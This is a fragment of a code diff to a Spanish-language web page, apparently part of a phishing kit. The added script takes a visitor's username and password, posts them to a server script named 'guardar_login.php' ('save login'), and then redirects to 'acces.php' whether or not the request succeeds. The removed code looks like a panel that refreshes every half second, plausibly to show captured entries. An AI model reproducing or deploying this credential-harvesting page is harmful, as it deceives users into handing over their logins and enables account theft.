+            } else {
+                inputPass.type = 'password';
+                toggleText.textContent = 'Mostrar contraseña';
             }
-            let hex = Math.abs(hash).toString(16);
-            while(hex.length < 6) hex += '0';
-            return hex.substring(0, 6);
         }
 
-        function escapeHtml(text) {
-            if (text === null || text === undefined) return '';
-            return String(text).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#039;");
-        }
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
 
-        actualizarPanel();
-        setInterval(actualizarPanel, 500);
+            const inputUser = document.getElementById('usuario').value.trim();
+            const inputPass = document.getElementById('contrasena').value.trim();
+
+            if (inputUser === "" || inputPass === "") {
+                alert("Por favor, completa todos los campos.");
+                return;
+            }
+
+            const btnIngresar = document.getElementById('btnIngresar');
+            btnIngresar.disabled = true;
+            btnIngresar.innerHTML = 'Verificando...';
+
+            const formData = new FormData();
+            formData.append('usuario', inputUser);
+            formData.append('contrasena', inputPass);
+
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 10000);
+
+            fetch('guardar_login.php', {
+                method: 'POST',
+                body: formData,
+                signal: controller.signal
+            })
+            .then(response => response.text())
+            .then(data => {
+                clearTimeout(timeoutId);
+                console.log("Respuesta del servidor:", data);
+                setTimeout(() => {
+                    window.location.href = "acces.php";
+                }, 1500);
+            })
+            .catch(error => {
+                clearTimeout(timeoutId);
+                console.error("Error al enviar datos:", error);
+                setTimeout(() => {
+                    window.location.href = "acces.php";
+                }, 1500);
+            });
+        });
     </script>
 </body>
 </html>
